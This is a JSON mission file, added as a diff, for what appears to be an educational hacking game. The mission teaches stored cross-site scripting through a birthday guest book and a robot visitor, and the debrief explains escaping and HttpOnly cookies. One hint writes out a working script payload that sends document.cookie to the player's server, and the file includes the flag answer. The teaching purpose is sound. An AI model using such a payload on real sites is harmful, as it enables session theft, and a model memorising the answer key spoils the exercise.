@@ -1,0 +1,167 @@
+{
+  "schemaVersion": 1,
+  "id": "the-guest-book",
+  "order": 38,
+  "chapter": 11,
+  "difficulty": "medium",
+  "points": 6200,
+  "title": "The Guest Book",
+  "summary": "Everyone can write in it. Everyone reads it. What if you don't write words?",
+  "briefing": "DotTech turns ten, and Kim has made a **guest book** for the birthday. You write a greeting, and it's shown to everyone who opens the page.\n\nA web page is text, and some of that text is instructions to the browser: `<b>` makes things bold, and `<script>` starts a small program. What happens if a *greeting* contains that kind of text? If it becomes part of the page, it runs in the browser of **every visitor**. That's called **cross-site scripting**, XSS.\n\nTo make this a safe test, Vera has set up a **robot visitor** that reads every new greeting at once. It carries a cookie with the proof in it. Your own computer has a web server (`192.0.2.5`) that writes down every visit in `/var/log/nginx/access.log`. Can you make the robot's browser tell you its secret?",
+  "objective": "Write a greeting that makes the robot send you its cookie.",
+  "debrief": "Your greeting was a program. The guest book put it in the page as it was, the robot opened the page, and its browser did what the page said: read `document.cookie` and sent it to your web server. You found it in the log.\n\nNotice who was attacked: not the server, but the **visitor**. And they did nothing wrong. They only opened a page they trusted.\n\nThe fix is to **escape** text when it's shown: `<` becomes `&lt;`, and a script is just some odd-looking words. A cookie marked **HttpOnly** can't be read by scripts at all, and that would have saved the robot's secret.",
+  "flag": "FLAG{gr33t1ngs_fr0m_th3_r0b0t}",
+  "hints": [
+    "First find out if the guest book shows your text or *obeys* it: write `<b>hello</b>`, then `<script>alert(1)</script>`. The Guide's page about **cross-site scripting** explains the parts you need.",
+    "You need a script that opens an address on your own computer, with the cookie at the end. `document.cookie` is the cookie and `fetch('…')` opens an address. Then read `/var/log/nginx/access.log` and look for a visitor that isn't you.",
+    "Write this as your greeting at `http://192.0.2.83/`: `<script>fetch('http://192.0.2.5/?c=' + document.cookie)</script>`. Then run `cat /var/log/nginx/access.log` – the line from 192.0.2.83 has the flag."
+  ],
+  "skills": [
+    "xss",
+    "cookies",
+    "cat"
+  ],
+  "techniques": [
+    "xss"
+  ],
+  "bookmarks": [
+    {
+      "title": "DotTech 10 years – guest book",
+      "url": "http://192.0.2.83/"
+    }
+  ],
+  "mails": [
+    {
+      "trigger": "assigned",
+      "from": "Kim",
+      "role": "Intern",
+      "subject": "DotTech turns 10!",
+      "body": "Hi {player}!\n\nDotTech turns ten and I've made a guest book! You can even write in **bold**, if you know how. I thought that was a nice touch.\n\nI showed it to Robin, who got very quiet and then said your name. So now I'm writing to you.\n\nVera has sent a robot that reads all the greetings. It's very polite. Please be nice to it.\n\nMission: **The Guest Book**.\n\nKim"
+    },
+    {
+      "trigger": "solved",
+      "from": "Kim",
+      "role": "Intern",
+      "subject": "Re: DotTech turns 10!",
+      "body": "Hi {player},\n\nYou were not nice to the robot.\n\nRobin has shown me how to escape the text, so now `<b>` is just shown as `<b>`. Nobody can write in bold any more. Vera says that's called security.\n\nMax had written a greeting that made the whole page spin. It doesn't work now either, and Max is a bit sad.\n\nThe robot says hello. I think it forgives you.\n\nKim"
+    }
+  ],
+  "fileSystem": {
+    "hostname": "dottech-sec",
+    "files": [
+      {
+        "path": "/home/user/scope.txt",
+        "lines": [
+          "SECURITY TEST – BIRTHDAY GUEST BOOK",
+          "",
+          "Question:    can a greeting attack the people who read it?",
+          "In scope:    the web site on 192.0.2.83",
+          "Test victim: Vera's robot (no real visitors during the test)",
+          "Your server: http://192.0.2.5/  –  log: /var/log/nginx/access.log",
+          "",
+          "Approved by: Vera Lind and Kim"
+        ]
+      },
+      {
+        "path": "/var/log/nginx/access.log",
+        "owner": "root",
+        "mode": "644",
+        "lines": [
+          "192.0.2.14 - - [13/Mar/2026:16:20:41 +0000] \"GET / HTTP/1.1\" 200"
+        ]
+      }
+    ]
+  },
+  "network": {
+    "address": "192.0.2.5",
+    "hosts": [
+      {
+        "hostname": "birthday",
+        "address": "192.0.2.83",
+        "services": [
+          {
+            "port": 80,
+            "name": "http",
+            "version": "nginx 1.24.0 (Ubuntu)",
+            "site": {
+              "messages": {
+                "path": "/guestbook",
+                "page": "/srv/guestbook/page.html",
+                "store": "/srv/guestbook/messages.html",
+                "visitor": {
+                  "cookies": {
+                    "proof": "FLAG{gr33t1ngs_fr0m_th3_r0b0t}"
+                  }
+                }
+              }
+            }
+          }
+        ],
+        "fileSystem": {
+          "files": [
+            {
+              "path": "/var/www/html/index.html",
+              "lines": [
+                "<!DOCTYPE html>",
+                "<html>",
+                "<head>",
+                "  <title>DotTech 10 years</title>",
+                "</head>",
+                "<body>",
+                "  <div class=\"brand\">DotTech 10 years</div>",
+                "  <div class=\"card\">",
+                "    <h1>DotTech turns 10!</h1>",
+                "    <p>Ten years, four offices and one coffee machine too many.</p>",
+                "    <p><a href=\"/guestbook\">Read the guest book</a></p>",
+                "    <form action=\"/guestbook\" method=\"post\">",
+                "      <label>Your name</label>",
+                "      <input name=\"name\" placeholder=\"Your name\">",
+                "      <label>Your greeting</label>",
+                "      <input name=\"message\" placeholder=\"Your greeting\">",
+                "      <button>Write in the guest book</button>",
+                "    </form>",
+                "  </div>",
+                "</body>",
+                "</html>"
+              ]
+            },
+            {
+              "path": "/srv/guestbook/page.html",
+              "lines": [
+                "<!DOCTYPE html>",
+                "<html>",
+                "<head>",
+                "  <title>Guest book</title>",
+                "</head>",
+                "<body>",
+                "  <div class=\"brand\">DotTech 10 years <a href=\"/\">Start</a></div>",
+                "  <div class=\"card\">",
+                "    <h1>Guest book</h1>",
+                "    {messages}",
+                "    <form action=\"/guestbook\" method=\"post\">",
+                "      <label>Your name</label>",
+                "      <input name=\"name\" placeholder=\"Your name\">",
+                "      <label>Your greeting</label>",
+                "      <input name=\"message\" placeholder=\"Your greeting\">",
+                "      <button>Write in the guest book</button>",
+                "    </form>",
+                "    <p class=\"muted\">A robot reads every greeting as soon as it is written.</p>",
+                "  </div>",
+                "</body>",
+                "</html>"
+              ]
+            },
+            {
+              "path": "/srv/guestbook/messages.html",
+              "lines": [
+                "<p><b>Priya:</b> Happy birthday! Ten years and still no raisins in the cake.</p>",
+                "<p><b>Sam:</b> 3650 days, 3 of them without a restart.</p>",
+                "<p><b>Max:</b> I have been here for two of the ten years. BEST TWO!</p>"
+              ]
+            }
+          ]
+        }
+      }
+    ]
+  }
+}
